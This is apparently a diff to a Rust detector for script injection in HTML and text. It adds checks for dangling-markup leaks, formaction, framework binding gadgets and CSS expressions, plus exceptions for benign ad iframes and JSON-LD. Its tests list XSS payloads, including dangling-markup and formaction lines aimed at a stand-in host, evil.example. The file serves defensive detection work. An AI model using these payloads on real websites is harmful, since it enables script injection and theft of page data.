@@ -57,7 +57,82 @@ pub fn surely_runs(s: &[u8]) -> bool {
         || memchr2_iter(b'<', b'"', &s).chain(memchr_iter(b'\'', &s)).next().is_some() && handles_event(&s)
         || in_address(&s, 1)
         || code::goes_on(&s)
-        || memchr(b'<', &s).is_some() && !is_whole(&s) && takes_fields(&s)
+        || memchr(b'<', &s).is_some() && !is_whole(&s) && (takes_fields(&s) || says_too_much(&s))
+        || code::is_riddle(&s)
+}
+
+/// Whether a tag says in an attribute what no editor writes: code in the name of the attribute (Vue), that the tag is a script, a page of another
+/// server in this one, a button that sends the form there, or an address in quotes that do not end, so that what follows on the page goes to that
+/// server: `<img src='//example.com?`
+fn says_too_much(s: &[u8]) -> bool {
+    let leads_away = |value: &[u8]| {
+        let starts = |front: &str| value.get(..front.len()).is_some_and(|start| start.eq_ignore_ascii_case(front.as_bytes()));
+        starts("//") || starts("http://") || starts("https://")
+    };
+    let is = |word: &[u8], names: &[&str]| names.iter().any(|name| word.eq_ignore_ascii_case(name.as_bytes()));
+    effort::tries(memchr_iter(b'<', s)).any(|at| {
+        let tag = &s[at + 1..];
+        let name = &tag[..tag.iter().take_while(|c| c.is_ascii_alphanumeric()).count()];
+        let (mut rest, mut is_page, mut away) = (&tag[name.len()..], false, false);
+        if !name.first().is_some_and(u8::is_ascii_alphabetic) {
+            return false;
+        }
+        loop {
+            rest = &rest[rest.iter().take_while(|c| c.is_ascii_whitespace() || **c == b'/').count()..];
+            let length = rest.iter().position(|c| c.is_ascii_whitespace() || matches!(c, b'=' | b'>' | b'<')).unwrap_or(rest.len());
+            // A tag without an end goes on in all tags behind it, and each of them is read by itself: <a href=<a href=<a
+            if length == 0 || effort::spend(32 + length / 8) {
+                // <object type=text/html><param name=url value=https://example.com>
+                return is_page && (away || rest.get(..256).unwrap_or(rest).windows(3).any(|part| part == b"://"));
+            }
+            let (attribute, behind) = rest.split_at(length);
+            rest = behind;
+            let is_bound = [":[", "@[", "#[", "v-on:[", "v-bind:[", "v-slot:["].iter().any(|front| attribute.starts_with(front.as_bytes()));
+            if is_bound && attribute.ends_with(b"]") && attribute.contains(&b'(') && attribute.contains(&b')') {
+                return true;
+            }
+            // Random signs are no tag.
+            if !attribute.iter().all(|c| c.is_ascii_alphanumeric() || b"-_:.@#[]()$*".contains(c)) {
+                return false;
+            }
+            let Some(value) = behind.trim_ascii_start().strip_prefix(b"=").map(<[u8]>::trim_ascii_start) else { continue };
+            let (value, end, is_closed) = match value {
+                [quote @ (b'"' | b'\''), value @ ..] => {
+                    let end = memchr(*quote, value);
+                    effort::spend(end.unwrap_or(value.len()) / 64);
+                    (value, end.unwrap_or(value.len()), end.is_some())
+                }
+                _ => (value, value.iter().position(|c| c.is_ascii_whitespace() || *c == b'>').unwrap_or(value.len()), true),
+            };
+            let inside = &value[..end];
+            rest = &value[(end + 1).min(value.len())..];
+            // A tag that ends right behind a value without quotes: <a b=c>
+            if value.get(end) == Some(&b'>') {
+                rest = &value[end..];
+            }
+            let goes_away = leads_away(inside);
+            let address = &inside[..inside.iter().position(|c| c.is_ascii_whitespace() || matches!(c, b'<' | b'>')).unwrap_or(end)];
+            let is_cut = !is_closed || address.len() < inside.len();
+            if goes_away && (is_cut && matches!(address.last(), Some(b'?' | b'=')) || is(attribute, &["formaction"]))
+                || !is_closed && is(name, &["base"])
+                || is(attribute, &["is", ":is", "v-bind:is"])
+                    && is(
+                        inside.trim_ascii_start().strip_prefix(b"'").map_or(inside, |word| word.strip_suffix(b"'").unwrap_or(word)),
+                        &["script"],
+                    )
+                || is(name, &["use"]) && is(attribute, &["href", "xlink:href"]) && inside.starts_with(b"//")
+                || attribute.len() > 3
+                    && is(&attribute[..3], &["ng-"])
+                    && (contains(inside, "constructor") || contains(inside, "orderby:") && inside.contains(&b'('))
+            {
+                return true;
+            }
+            is_page |= is(name, &["object", "embed"])
+                && is(attribute, &["type"])
+                && is(inside, &["text/html", "application/xhtml+xml", "text/x-scriptlet"]);
+            away |= goes_away;
+        }
+    })
 }
 
 /// With every %41 as the sign that it stands for. Nothing: there is none.
@@ -78,9 +153,36 @@ fn without_percent(s: &[u8]) -> Option<Vec<u8>> {
 fn in_page(s: &[u8]) -> bool {
     let plain = simple(s);
     acts(&plain, 1)
-        || code::runs(s, Kind::Page)
+        || code::runs(s, Kind::Page) && !code::is_uncalled(s)
+        || with_plain_blanks(s).is_some_and(|text| code::runs(&text, Kind::Page) && !code::is_uncalled(&text))
         || without_marks(&plain).is_some_and(|text| acts(&text, 1))
-        || without_tags(&plain).is_some_and(|text| has_tag(&text, false) || handles_event(&text) || code::runs(&text, Kind::Page))
+        || without_tags(&plain)
+            .is_some_and(|text| has_tag(&text, false) || handles_event(&text) || code::runs(&text, Kind::Page) && !code::is_uncalled(&text))
+}
+
+/// With a plain blank or the end of a line for each of the many others that a program in a page may have between its words. Nothing: there is none.
+fn with_plain_blanks(s: &[u8]) -> Option<Vec<u8>> {
+    let other = |at: usize| match &s[at..] {
+        [0xe2, 0x80, 0xa8 | 0xa9, ..] => Some((b'\n', 3)),
+        [0xe2, 0x80, 0x80..=0x8a | 0xaf, ..]
+        | [0xe2, 0x81, 0x9f, ..]
+        | [0xe3, 0x80, 0x80, ..]
+        | [0xe1, 0x9a, 0x80, ..]
+        | [0xef, 0xbb, 0xbf, ..] => Some((b' ', 3)),
+        [0xc2, 0xa0, ..] => Some((b' ', 2)),
+        _ => None,
+    };
+    if s.is_ascii() || effort::spend(s.len() / 8) {
+        return None;
+    }
+    let first = (0..s.len()).find(|at| s[*at] >= 0x80 && other(*at).is_some())?;
+    let (mut plain, mut at) = (s[..first].to_vec(), first);
+    while let Some(&c) = s.get(at) {
+        let (sign, length) = other(at).unwrap_or((c, 1));
+        plain.push(sign);
+        at += length;
+    }
+    Some(plain)
 }
 
 /// A form that sends a password to another server, or one that does not end, so that the next fields of the page belong to it as well.
@@ -122,8 +224,10 @@ fn binds(s: &[u8]) -> bool {
         }
         let value = &s[at + 1..];
         let value = &value[..value.iter().position(|c| c.is_ascii_whitespace() || *c == b'>').unwrap_or(value.len())];
-        effort::spend(value.len());
-        !matches!(value.first(), Some(b'"' | b'\'')) && code::runs(&with_signs(value), Kind::Page)
+        !matches!(value.first(), Some(b'"' | b'\'')) && {
+            effort::spend(value.len());
+            code::runs(&with_signs(value), Kind::Page)
+        }
     })
 }
 
@@ -135,7 +239,7 @@ fn acts(s: &[u8], depth: u8) -> bool {
         || in_address(s, depth)
         || in_style(s)
         || contains(s, "+adw") && contains(s, "utf-7")
-        || !is_whole(s) && (takes_fields(s) || binds(s))
+        || !is_whole(s) && (takes_fields(s) || binds(s) || says_too_much(s))
 }
 
 /// Without the signs that browsers go over within words, and with the plain letters that programs make of some others:
@@ -357,6 +461,9 @@ fn is_active(rest: &[u8], inside: &[u8], is_whole: bool, has_data: bool) -> bool
     let name = name.rsplit(|c| *c == b':').next().unwrap_or(name);
     let is = |names: &[&str]| names.iter().any(|n| name.eq_ignore_ascii_case(n.as_bytes()));
     let has = |words: &[&str]| words.iter().any(|w| !effort::spend(inside.len() / 4) && contains(inside, w));
+    if is(&["script"]) && is_data(&inside[6.min(inside.len())..]) {
+        return false;
+    }
     // <base href="/">
     let is_own = || {
         memmem::find(&inside.to_ascii_lowercase(), b"href=").is_some_and(|at| matches!(inside[at + 5..].trim_ascii_start(), [b'"' | b'\'', b'/', next, ..] | [b'/', next, ..] if !matches!(next, b'/' | b'\\')))
@@ -366,7 +473,7 @@ fn is_active(rest: &[u8], inside: &[u8], is_whole: bool, has_data: bool) -> bool
             || is(&["base"]) && is_own()
             || is(&["iframe"]) && !has(&["srcdoc"])
             || is(&["meta"]) && !has(&["refresh", "cookie"]))
-        || is(&["iframe"]) && is_embedded(inside)
+        || is(&["iframe"]) && (is_embedded(inside) || is_blank(inside))
     {
         return false;
     }
@@ -382,6 +489,23 @@ fn is_active(rest: &[u8], inside: &[u8], is_whole: bool, has_data: bool) -> bool
         || is_split(rest, b"script")
 }
 
+/// Whether the attributes of a tag for a script say that it holds data, of which a browser runs nothing and for which it asks no server:
+/// `<script type="application/ld+json">`. The first `type` counts.
+fn is_data(mut rest: &[u8]) -> bool {
+    loop {
+        let attribute = rest.trim_ascii_start();
+        let (name, value) = attribute.split_at(attribute.iter().take_while(|c| c.is_ascii_alphabetic() || **c == b'-').count());
+        let Some([b'=', quote @ (b'"' | b'\''), value @ ..]) = (!name.is_empty() && attribute.len() < rest.len()).then_some(value) else {
+            return false;
+        };
+        let Some(end) = memchr(*quote, value) else { return false };
+        if name.eq_ignore_ascii_case(b"type") {
+            return [&b"application/ld+json"[..], b"application/json"].iter().any(|kind| value[..end].eq_ignore_ascii_case(kind));
+        }
+        rest = &value[end + 1..];
+    }
+}
+
 /// A video or a map as every editor puts it into a text: an address on another server with a path, in quotes, and a size or the right to fill the
 /// screen. That page has no way into this one.
 fn is_embedded(inside: &[u8]) -> bool {
@@ -395,6 +519,58 @@ fn is_embedded(inside: &[u8]) -> bool {
     path.and_then(|rest| rest.splitn(2, |c| *c == b'/').nth(1)).is_some_and(|path| !path.is_empty())
         && ["width", "height", "allowfullscreen"].iter().any(|word| contains(inside, word))
         && !["srcdoc", "opacity", "fixed", "z-index", "100vh", "<"].iter().any(|word| contains(inside, word))
+}
+
+/// A frame with nothing in it, as the scripts of advertisers add them: `iframe name="a" src="about:blank" style="display:none"`. Everything has to be
+/// known, because any other attribute could bring a page or a script.
+fn is_blank(inside: &[u8]) -> bool {
+    const KNOWN: [&str; 21] = [
+        "id",
+        "name",
+        "class",
+        "title",
+        "style",
+        "width",
+        "height",
+        "border",
+        "frameborder",
+        "scrolling",
+        "marginwidth",
+        "marginheight",
+        "hspace",
+        "vspace",
+        "topmargin",
+        "leftmargin",
+        "allowfullscreen",
+        "allowtransparency",
+        "loading",
+        "role",
+        "tabindex",
+    ];
+    let mut rest = &inside[6..];
+    loop {
+        let attribute = rest.trim_ascii_start();
+        if attribute.is_empty() {
+            return true;
+        }
+        let length = attribute.iter().take_while(|c| c.is_ascii_alphabetic()).count();
+        let (name, value) = attribute.split_at(length);
+        let is = |known: &str| name.eq_ignore_ascii_case(known.as_bytes());
+        if attribute.len() == rest.len() || !is("src") && !KNOWN.iter().any(|known| is(known)) {
+            return false;
+        }
+        rest = match value {
+            [b'=', quote @ (b'"' | b'\''), value @ ..] => {
+                let Some(end) = memchr(*quote, value) else { return false };
+                if is("src") && !value[..end].is_empty() && !value[..end].eq_ignore_ascii_case(b"about:blank") {
+                    return false;
+                }
+                &value[end + 1..]
+            }
+            [b'=', ..] => return false,
+            _ => value,
+        };
+    }
 }
 
 /// `s`: begins with this word, and there are signs between its letters: s/cript, scr\ipt
@@ -662,6 +838,11 @@ fn in_address(s: &[u8], depth: u8) -> bool {
             return false;
         }
         let word = before(s, at);
+        // supportsJavaScript:1 is the name of something else.
+        let letters = s[..at].iter().rev().take_while(|c| c.is_ascii_alphabetic()).count();
+        if letters > 10 && s[at - letters..at].to_ascii_lowercase().ends_with(b"javascript") {
+            return false;
+        }
         // "javascript:void(0)" is over with the quote.
         let rest = || {
             let rest = &s[at + 1..];
@@ -677,7 +858,8 @@ fn in_address(s: &[u8], depth: u8) -> bool {
             word if word.ends_with(b"script") || word == b"mocha" => {
                 // Only old browsers knew the others, so nobody has them for anything else.
                 [&b"vbscript"[..], b"livescript", b"mocha"].iter().any(|w| word.ends_with(w))
-                    || word.ends_with(b"javascript") && { code::runs_in_address(rest()) }
+                    // In the text of a function that nobody calls it is no address: function onclick(event){javascript:go()}
+                    || word.ends_with(b"javascript") && code::runs_in_address(rest()) && !code::is_uncalled(s)
             }
             word if word.ends_with(b"data") => is_page(rest(), depth),
             _ => false,
@@ -748,6 +930,18 @@ fn is_page(rest: &[u8], depth: u8) -> bool {
 
 /// Styles that old browsers run or that bring other files with them.
 fn in_style(s: &[u8]) -> bool {
+    // width:expression(alert(1)). "I have found this expression (that is what she said)" has no property in front of it.
+    let has_expression = |s: &[u8]| {
+        effort::tries(memchr2_iter(b'e', b'E', s)).any(|at| {
+            let Some(rest) = s[at..].get(10..).filter(|_| s[at..at + 10].eq_ignore_ascii_case(b"expression")) else { return false };
+            let (before, is_joined) = (&s[..at], rest.starts_with(b"("));
+            let from = before.iter().rposition(|c| matches!(c, b';' | b'{' | b'}' | b'\n')).map_or(0, |n| n + 1);
+            let property = before[from..].trim_ascii_end();
+            rest.trim_ascii_start().starts_with(b"(")
+                && !effort::spend(property.len() / 8)
+                && if is_joined { property.iter().any(|c| matches!(c, b':' | b'=')) } else { matches!(property.last(), Some(b':' | b'=')) }
+        })
+    };
     let read = |s: &[u8]| {
         // Two letters of each word: expression, binding, behavior, @import
         let may_be = super::has_pair(s, |a, b| {
@@ -772,7 +966,7 @@ fn in_style(s: &[u8]) -> bool {
             let value = &rest[..rest.iter().position(|c| matches!(c, b';' | b'}')).unwrap_or(rest.len())];
             !effort::spend(value.len() / 4) && contains(value, "url")
         };
-        behind("expression", b'(', &|_| true) && s.iter().any(|c| matches!(c, b':' | b'='))
+        has_expression(s)
             || behind("-moz-binding", b':', &|_| true)
             || ["behavior", "behaviour", "binding"].into_iter().any(|word| behind(word, b':', &fetches))
             || contains(s, "@import") && contains(s, "style")
@@ -862,6 +1056,12 @@ mod tests {
             "\"autof<x>ocus o<x>nfocus=alert<x>(1)//",
             "<D3/OnMouSEenTer=[2].find(prompt)>z",
             "<x onnewevent=alert(1)>",
+            "(()=>{alert(1)})()",
+            "function(){}\nalert(1)",
+            "()=>{/*\"*/}\nalert(1);{/*\"*/}",
+            "<iframe src=\"about:blank\" onload=\"alert(1)\"></iframe>",
+            "<iframe src=\"about:blank\" srcdoc=\"&lt;script>alert(1)&lt;/script>\"></iframe>",
+            "<iframe name=\"a\" src=\"//evil.example\"></iframe>",
             "<x ondragstart=&Tab;parent&Tab;['open']&Tab;&lpar;&rpar; draggable=True>",
             "<x onclick=\"self['wind'+'ow']['one'+'rror']=alert;throw 1;\">",
             "<body onload=;a1={x:document};;_=a1.x;_.write(1);;>",
@@ -916,6 +1116,19 @@ mod tests {
             "<b oncontentvisibilityautostatechange=\"/*a*/x()//b\" style=\"content-visibility:auto\">c</b>",
             "<math title='a'><a href='javascript:/*b*/x()//c'>d</a></math>",
             "a<form action=//example.com>b<input name=\"c\">",
+            "<img title=a src='//evil.example/b?c=",
+            "<p is=script text=go()>",
+            "<svg><use xlink:href=\"//evil.example/a.svg#b\">",
+            "<button formaction=https://evil.example/a>b</button>",
+            "<object type=text/html><param name=url value=https://evil.example></object>",
+            "<p @[a.constructor`b()`()]>c</p>",
+            "<p style=\"a:expression(go())\">b</p>",
+            "<script type=\"text/javascript\" type=\"application/ld+json\">go()</script>",
+            "function a(){}a(alert(1))",
+            "function(){}\nalert(1)",
+            "x alert(1)",
+            "　alert(1)",
+            "'-top[`${`a`}lert`](1)-'",
         ]
         .into_iter()
         .filter(|text| !runs(text.as_bytes()));
@@ -947,6 +1160,13 @@ mod tests {
     #[test]
     fn knows_what_no_browser_would_run() {
         let found = [
+            "This [answer](http://a.example/a/371502/44619) has a few examples with the word written in lowercase.",
+            "I have found this expression (that's what she said) on the Internet translated as \"a = b\": why?",
+            "What is the most appropriate expression (for a public): \"Use intention\" or \"Intention of use\"?",
+            "<iframe name=\"__launchpadLocator\" style=\"display: none;\"></iframe>",
+            "II(1):<iframe marginwidth=\"0\" scrolling=\"no\" frameborder=\"0\" id=\"1d\" width=\"0\" src=\"about:blank\" name=\"__pb_locator__\"></iframe>",
+            "function(namePage){var is=(typeof namePage!=='undefined');try{window.ueDataLayer.reload();document.cookie='a}b'}catch(e){}}",
+            "()=>{window.__gsiEarlyAbortSilent?.(\"yielded\"),I&&I(),(0,N.XB)({event:\"start\"})}",
             "<a href=\"#\" onclick=\"tabs[i]('a')\">",
             "<a href=\"#\" onclick=\"var top=5;show(top)\">",
             "",
@@ -986,6 +1206,10 @@ mod tests {
             "a < b and c > d",
             "<a class=\"button\" title=\"Read (more)\">on = off</a>",
             "onload=1;onclick=2",
+            "<script type=\"application/ld+json\">{\"@type\":\"Shop\",\"name\":\"A & B\"}</script>",
+            "function onclick(event){javascript:location.href='/cart/'}",
+            "supportsJavaScript:1|b:=",
+            "function(){for(var a,b=[],c=0;c<b;c++)b[c]=a;window.open(\"/a\",\"_blank\")}",
         ]
         .into_iter()
         .filter(|text| runs(text.as_bytes()));
